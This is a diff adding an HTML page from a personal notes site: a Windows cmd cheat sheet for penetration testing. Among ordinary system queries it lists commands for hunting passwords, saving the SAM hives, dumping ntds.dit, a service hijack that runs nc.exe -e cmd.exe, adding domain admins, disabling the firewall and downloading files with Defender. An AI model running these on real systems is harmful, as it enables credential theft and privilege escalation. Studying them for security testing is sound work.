@@ -1,0 +1,153 @@
+<!DOCTYPE html>
+<html lang="en-US">
+<head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>cmd | NOTES.6R3G.FR</title>
+<meta name="robots" content="index, follow">
+<meta name="description" content="Cheats navi : cmd.">
+<link rel="preload" href="/fonts/ibm-plex-mono-latin-400-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/css/main.min.a5be083a9b3714f887b5fce109e7dba2b182c11d981cd18181a9abf6581ce1df.css" integrity="sha256-pb4IOps3FPiHtfzhCefborGCwR2YHNGBgamr9lgc4d8=">
+<style>
+   
+  :root { --label-figure: "Figure"; --label-colon: ":"; }
+</style>
+
+</head>
+<body><header>
+  <div>
+    <a class="title" href="/">NOTES.6R3G.FR</a>
+  </div>
+  <div>
+    <nav>
+      <input type="checkbox" id="menu-toggle" class="menu-toggle">
+      <label for="menu-toggle" class="hamburger" aria-label="Menu">☰</label>
+      <ul class="nav-links">
+        <li><a class="menu" href="https://blog.6r3g.fr/">BLOG</a></li>
+        <li><a class="menu" href="/">NOTES</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+  <main>
+<h1 class="note-title">cmd</h1>
+<ul class="tags note-tags">
+  <li><a href="/tags/cmd/">#cmd</a></li>
+</ul>
+<div class="content">
+  <aside class="note note-info" role="note">
+<p class="note-label"><strong>Info:</strong></p>
+<p>Note générée depuis <a href="https://github.com/6r3g/cheats/blob/main/cmd.cheat" target="_blank" rel="noopener"><code>cmd.cheat</code></a>, le cheat navi qui fait référence : modifiez le cheat, pas cette note.</p>
+</aside><h2 id="useful-command-lines">Useful command lines<a class="pil" href="#useful-command-lines" aria-label="Link to this section">§</a></h2><p>List directory content</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">dir</span></span></code></pre></div><p>Show file content (as cat)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">type</span> <span class="p">&lt;</span>file&gt;</span></span></code></pre></div><p>Search</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">findstr /i <span class="p">&lt;</span>word&gt;</span></span></code></pre></div><p>Get info system</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">systeminfo</span></span></code></pre></div><p>Get info system limited</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">systeminfo <span class="p">|</span> findstr /B /C:<span class="s2">&#34;OS Name&#34;</span> /C:<span class="s2">&#34;OS Version&#34;</span></span></span></code></pre></div><p>Find passwords</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">findstr /si &#39;password&#39; *.txt *.xml *.docx</span></span></code></pre></div><p>Find passwords - group policy preference (ms14-025)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">findstr /S /I cpassword \\<span class="p">&lt;</span>FQDN<span class="p">&gt;</span>\sysvol\<span class="p">&lt;</span>FQDN<span class="p">&gt;</span>\policies\*.xml</span></span></code></pre></div><p>Get patches</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">wmic qfe get Caption,Description,HotFixID,InstalledOn</span></span></code></pre></div><p>Get hostname</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">hostname</span></span></code></pre></div><p>Show environment - List all environment variables</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">set</span></span></code></pre></div><p>Dns request for DC</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">nslookup -type=any <span class="p">&lt;</span>userdnsdomain<span class="p">&gt;</span>.</span></span></code></pre></div><p>Show mounted disks</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">wmic logicaldisk get caption,description,providername</span></span></code></pre></div><p>Show recycle bin</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">dir</span> C:\$Recycle.Bin /s /b</span></span></code></pre></div><p>Get architecture</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">wmic os get osarchitecture <span class="p">||</span> <span class="k">echo</span> <span class="nv">%PROCESSOR_ARCHITECTURE%</span></span></span></code></pre></div><p>List scheduled tasks</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">schtasks /query /fo LIST /v</span></span></code></pre></div><p>List one scheduled task</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">schtasks /query /fo LIST <span class="mi">2</span><span class="p">&gt;</span>nul <span class="p">|</span> findstr <span class="p">&lt;</span>taskname&gt;</span></span></code></pre></div><p>List process</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">tasklist /V</span></span></code></pre></div><p>List process and links to started services</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">tasklist /SVC</span></span></code></pre></div><p>List windows service started (1)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net start</span></span></code></pre></div><p>List services (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">wmic service list brief</span></span></code></pre></div><p>List services (3)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">sc query</span></span></code></pre></div><p>List installed software (1)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">dir</span> /a <span class="s2">&#34;C:\Program Files&#34;</span></span></span></code></pre></div><p>List installed software (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">dir</span> /a <span class="s2">&#34;C:\Program Files (x86)&#34;</span></span></span></code></pre></div><p>List installed software (3)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">reg query HKEY_LOCAL_MACHINE\SOFTWARE</span></span></code></pre></div><p>Show lsa cached credentials value</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">reg query <span class="s2">&#34;HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon&#34;</span></span></span></code></pre></div><p>Register query word password (1)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">reg query HKLM /f password /t REG_SZ /s</span></span></code></pre></div><p>Register query word password (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">reg query HKCU /f password /t REG_SZ /s</span></span></code></pre></div><p>Register query extract SAM</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">When the Windows operating system is running, the hives are in use and mounted. The command-line tool named reg can be used to export them.</span></span></code></pre></div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">reg save HKLM\SAM &#39;C:\Windows\Temp\sam.save&#39;
+</span></span><span class="line"><span class="cl">reg save HKLM\SECURITY &#39;C:\Windows\Temp\security.save&#39;
+</span></span><span class="line"><span class="cl">reg save HKLM\SYSTEM &#39;C:\Windows\Temp\system.save&#39;</span></span></code></pre></div><p>Create shadow copy</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">wmic shadowcopy call create Volume=&#39;C:\&#39;</span></span></code></pre></div><p>List shadow copy</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">vssadmin list shadows</span></span></code></pre></div><p>Check service privilege</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">accesschk.exe /accepteula -ucqv <span class="p">&lt;</span>service_name&gt;</span></span></code></pre></div><p>Reconfigure service</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">sc config <span class="p">&lt;</span>service<span class="p">&gt;</span> binpath= <span class="s2">&#34;C:\nc.exe -nv 127.0.0.1 4444 -e C:\WINDOWS\System32\cmd.exe&#34;</span></span></span></code></pre></div><p>Change service</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">sc config <span class="p">&lt;</span>service<span class="p">&gt;</span> obj= <span class="s2">&#34;.\LocalSystem&#34;</span> password= <span class="s2">&#34;&#34;</span></span></span></code></pre></div><p>Start service</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net start <span class="p">&lt;</span>service&gt;</span></span></code></pre></div><p>Check permission (1)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">accesschk.exe /accepteula -dqv <span class="s2">&#34;&lt;file&gt;&#34;</span></span></span></code></pre></div><p>Check permission (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">cacls <span class="s2">&#34;&lt;file&gt;&#34;</span></span></span></code></pre></div><p>Find weak folder permission</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">accesschk.exe -uwdqs Users <span class="p">&lt;</span>c<span class="p">&gt;</span>:\</span></span></code></pre></div><p>Find weak file permission</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">accesschk.exe -uwqs Users <span class="p">&lt;</span>c<span class="p">&gt;</span>:\</span></span></code></pre></div><p>Add user</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net user <span class="p">&lt;</span>username<span class="p">&gt;</span> &lt;password<span class="p">&gt;</span> /ADD</span></span></code></pre></div><p>Add user to domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net user <span class="p">&lt;</span>username<span class="p">&gt;</span> &lt;password<span class="p">&gt;</span> /ADD /DOMAIN</span></span></code></pre></div><p>Add user as admin</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net localgroup administrators <span class="p">&lt;</span>username<span class="p">&gt;</span> /add</span></span></code></pre></div><p>Run as over user</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">runas /user:<span class="p">&lt;</span>domain<span class="p">&gt;</span>\<span class="p">&lt;</span>user<span class="p">&gt;</span> cmd.exe</span></span></code></pre></div><p>Whoami - All info about me, take a look at the enabled tokens</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">whoami /all</span></span></code></pre></div><p>Whoami privilegied</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">whoami /priv</span></span></code></pre></div><p>List all users</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net users</span></span></code></pre></div><p>List domain admins (fr)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;Admins du domaine&#34;</span></span></span></code></pre></div><p>Infos about a user</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net user <span class="p">&lt;</span>username&gt;</span></span></code></pre></div><p>Infos about password policy</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net accounts</span></span></code></pre></div><p>Who logged in</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">qwinsta</span></span></code></pre></div><p>List credentials</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">cmdkey /list</span></span></code></pre></div><p>Show local groups</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net localgroup</span></span></code></pre></div><p>Show specific local group</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net localgroup <span class="p">&lt;</span>group_name&gt;</span></span></code></pre></div><p>Show domain group users</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group /domain <span class="p">&lt;</span>domain_group_name&gt;</span></span></code></pre></div><p>Get domain name</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">echo</span> <span class="nv">%USERDOMAIN%</span></span></span></code></pre></div><p>Get domain name (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">echo</span> <span class="nv">%USERDNSDOMAIN%</span></span></span></code></pre></div><p>Get computer domain name (3)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">systeminfo <span class="p">|</span> findstr /B /C:<span class="s2">&#34;Domain&#34;</span></span></span></code></pre></div><p>Get name of the DC</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">echo</span> <span class="nv">%logonserver%</span></span></span></code></pre></div><p>Get name of the dc (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">set</span> <span class="nv">logonserver #Get name of the domain controller</span></span></span></code></pre></div><p>List of domain groups</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group /domain</span></span></code></pre></div><p>List of computer connected to the domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;domain computers&#34;</span> /domain</span></span></code></pre></div><p>List all PCs of the domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net view /domain</span></span></code></pre></div><p>List domain controllers</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">nltest /dclist:<span class="p">&lt;</span>domain&gt;</span></span></code></pre></div><p>List pc accounts of domain controllers</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;Domain Controllers&#34;</span> /domain</span></span></code></pre></div><p>List users with domain admin privileges</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;Domain Admins&#34;</span> /domain</span></span></code></pre></div><p>Add user to domain admin group</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;Domain Admins&#34;</span> <span class="p">&lt;</span>username<span class="p">&gt;</span> /add /domain</span></span></code></pre></div><p>Add user to domain admin group - FR</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net group <span class="s2">&#34;Admins du domaine&#34;</span> <span class="p">&lt;</span>username<span class="p">&gt;</span> /add /domain</span></span></code></pre></div><p>List users that belongs to the administrators group inside the domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net localgroup administrators /domain</span></span></code></pre></div><p>List all domain users</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net user /domain</span></span></code></pre></div><p>Get user domain information</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net user <span class="p">&lt;</span>username<span class="p">&gt;</span> /domain</span></span></code></pre></div><p>Domain password and lockout policy</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net accounts /domain</span></span></code></pre></div><p>Get mapping of the trust relationships</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">nltest /domain_trusts</span></span></code></pre></div><p>All interfaces</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">ipconfig /all</span></span></code></pre></div><p>Print all routes</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">route print</span></span></code></pre></div><p>List of know hosts</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">arp -a</span></span></code></pre></div><p>List open ports</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netstat -ano</span></span></code></pre></div><p>Show hosts file</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">type</span> C:\WINDOWS\System32\drivers\etc\hosts</span></span></code></pre></div><p>List hidden files</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">dir</span> /a:h <span class="p">&lt;</span>path&gt;</span></span></code></pre></div><p>Recursive list</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="k">dir</span> /s /b</span></span></code></pre></div><p>Show firewall state</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh firewall show state</span></span></code></pre></div><p>Show firewall config</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh firewall show config</span></span></code></pre></div><p>Turn off firewall</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh Advfirewall set allprofiles state off</span></span></code></pre></div><p>Turn off firewall (2)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh firewall set opmode disable</span></span></code></pre></div><p>Turn on firewall</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh Advfirewall set allprofiles state on</span></span></code></pre></div><p>Firewall open port RDP</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">netsh firewall add portopening TCP 3389 <span class="s2">&#34;Remote Desktop&#34;</span></span></span></code></pre></div><p>Dump ntds.dit (Windows &gt;= 2008 server) - method 1</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">ntdsutil <span class="s2">&#34;ac i ntds&#34;</span> <span class="s2">&#34;ifm&#34;</span> <span class="s2">&#34;create full c:\temp&#34;</span> q q</span></span></code></pre></div><p>Dump ntds.dit (Windows &gt;= 2008 server) - method 2</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">esentutl.exe /y /vss c:\windows\ntds\ntds.dit /d c:\folder\ntds.dit</span></span></code></pre></div><p>Dump ntds.dit (Windows &lt;= 2003 server)</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net start vss <span class="p">&amp;&amp;</span> vssadmin create shadow /for=c: <span class="p">&amp;&amp;</span> vssadmin list shadows <span class="p">&amp;&amp;</span> <span class="k">copy</span> \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\windows\ntds\ntds.dit C:\temp</span></span></code></pre></div><p>List of computer</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net view</span></span></code></pre></div><p>List of computer shares on the domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net view /all /domain <span class="p">&lt;</span>domain_name&gt;</span></span></code></pre></div><p>List share of a computer</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net view \\<span class="p">&lt;</span>ip<span class="p">&gt;</span> \ALL</span></span></code></pre></div><p>Mount share locally</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net use x: \\<span class="p">&lt;</span>ip<span class="p">&gt;</span>\<span class="p">&lt;</span>share_name&gt;</span></span></code></pre></div><p>Check current share</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">net share</span></span></code></pre></div><p>Windows download file with windows defender</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl"><span class="s2">&#34;c:\ProgramData\Microsoft\Windows Defender\Platform\4.18.2008.9-0\mpcmdrun.exe&#34;</span> -DownloadFile -url <span class="p">&lt;</span>url<span class="p">&gt;</span> -path <span class="p">&lt;</span>result_file&gt;</span></span></code></pre></div><p>Windows download file with windows defender</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">mpcmdrun.exe -DownloadFile -url <span class="p">&lt;</span>url<span class="p">&gt;</span> -path <span class="p">&lt;</span>result_file&gt;</span></span></code></pre></div><p>Find AD IP - show domain name and dns</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">nmcli dev show <span class="p">&lt;</span>interface&gt;</span></span></code></pre></div><p>Nslookup AD - domain</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-bat" data-lang="bat"><span class="line"><span class="cl">nslookup -type=SRV _ldap._tcp.dc._msdcs.<span class="p">&lt;</span>domain_name&gt;</span></span></code></pre></div></div>
+  </main><footer>
+  <div>
+    <div>
+      <br>
+      <span class="theme-info">
+        Powered by <a href="https://gohugo.io/">Hugo</a> with <a href="https://github.com/6r3g/hugo-theme-rfcish-notes">RFCish-notes</a>
+      </span>
+      <span class="copyright">6r3g © 2026 </span>
+    </div>
+  </div>
+</footer>
+
+</body>
+</html>
